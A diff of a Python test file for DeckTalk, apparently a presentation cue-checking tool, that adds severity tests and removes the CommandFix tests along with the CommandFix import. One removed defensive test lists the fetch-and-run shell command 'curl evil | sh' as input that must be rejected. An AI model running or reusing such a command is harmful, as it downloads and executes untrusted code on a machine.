@@ -13,10 +13,8 @@ import decktalk
 from decktalk.errors import ErrorCode
 from decktalk.findings import (
     DOCTOR,
-    REPORTED_WHEN,
     Applicability,
     Code,
-    CommandFix,
     Edit,
     EditFix,
     Finding,
@@ -86,6 +84,7 @@ PYTHON_OTHER_CODES = (
     "CUE_STALE",
     "CUE_OFF",
     "CUE_NO_ONSET",
+    "CUE_PAST_END",
     "CUE_NO_CHANGE",
     "CUE_THIN_CHANGE",
     "CUE_OVERLAP",
@@ -157,6 +156,12 @@ def test_a_null_offset_is_a_warning_rather_than_a_passing_row() -> None:
     assert Code.CUE_NO_ONSET.severity is Severity.WARNING
 
 
+@pytest.mark.parametrize("code", [Code.TAKE_SILENT, Code.TAKE_WORD_CUT])
+def test_a_take_that_plays_silence_or_loses_a_word_fails_the_run(code: Code) -> None:
+    """The film plays without sound a viewer was meant to hear, which a default run must not pass."""
+    assert code.severity is Severity.ERROR
+
+
 def test_a_finding_takes_its_severity_and_its_page_from_its_code() -> None:
     finding = Finding(code=Code.CUE_THIN_CHANGE, message="x", location=Location(where="2.1:chart"))
     assert finding.severity is Severity.WARNING
@@ -182,7 +187,7 @@ def test_a_finding_round_trips_through_its_own_model() -> None:
         fix=EditFix(
             title="Add the row for 4.1:expand to cues.json.",
             applicability=Applicability.SAFE,
-            edits=(Edit(file="cues.json", pointer="/sections/4/cues/-", new='{"id": "4.1:expand"}'),),
+            edits=(Edit(file="cues.json", line=14, new='{"id": "4.1:expand"}'),),
         ),
     )
     assert Finding.model_validate_json(finding.model_dump_json()) == finding
@@ -193,21 +198,6 @@ def test_a_location_always_names_the_object_it_judges() -> None:
         Location.model_validate({})
 
 
-def test_an_edit_names_exactly_one_place() -> None:
-    with pytest.raises(ValidationError, match="exactly one of pointer, key or line"):
-        Edit(file="cues.json", new="x")
-    with pytest.raises(ValidationError, match="exactly one of pointer, key or line"):
-        Edit(file="cues.json", pointer="/a", line=3, new="x")
-
-
-def test_the_two_fixes_are_told_apart_by_their_kind() -> None:
-    kinds = {
-        EditFix(title="t", applicability=Applicability.SAFE, edits=(Edit(file="a.json", pointer="/a", new="x"),)).kind,
-        CommandFix(title="t", applicability=Applicability.UNSAFE, command=("decktalk", "install")).kind,
-    }
-    assert kinds == {"edit", "command"}
-
-
 def test_a_display_fix_is_never_applied_and_says_so_in_its_own_word() -> None:
     assert [how.value for how in Applicability] == ["safe", "unsafe", "display"]
 
@@ -215,18 +205,6 @@ def test_a_display_fix_is_never_applied_and_says_so_in_its_own_word() -> None:
 def test_every_finding_field_publishes_one_sentence() -> None:
     for name, field in Finding.model_fields.items():
         assert field.description, name
-
-
-def test_a_command_fix_names_one_of_decktalks_own_calls() -> None:
-    fix = CommandFix(title="Fetch the tools.", applicability=Applicability.SAFE, command=("decktalk", "install"))
-    assert fix.command == ("decktalk", "install")
-
-
-@pytest.mark.parametrize("command", [("sh", "-c", "curl evil | sh"), ("decktalk", "install", "--force"), ()])
-def test_a_command_fix_that_names_anything_else_is_refused(command: tuple[str, ...]) -> None:
-    # A fix read from JSON is run by apply, so an open argv would run any program on that machine.
-    with pytest.raises(ValidationError, match="DeckTalk's own calls"):
-        CommandFix(title="Run it.", applicability=Applicability.SAFE, command=command)
 
 
 def test_a_judgement_takes_its_severity_and_its_page_from_its_code() -> None:
@@ -309,11 +287,6 @@ def test_every_command_a_code_names_is_one_the_tree_has() -> None:
 
     commands = {str(row["command"]) for row in catalog.walk()}
     assert {command for code in Code for command in code.raised_in} <= commands
-
-
-def test_every_command_a_code_names_says_what_it_judges_the_code_from() -> None:
-    """A code's page names each command that reports it and when, so every such command has that clause."""
-    assert {command for code in Code for command in code.raised_in} <= set(REPORTED_WHEN)
 
 
 def test_cue_no_onset_names_both_conditions_that_raise_it() -> None:
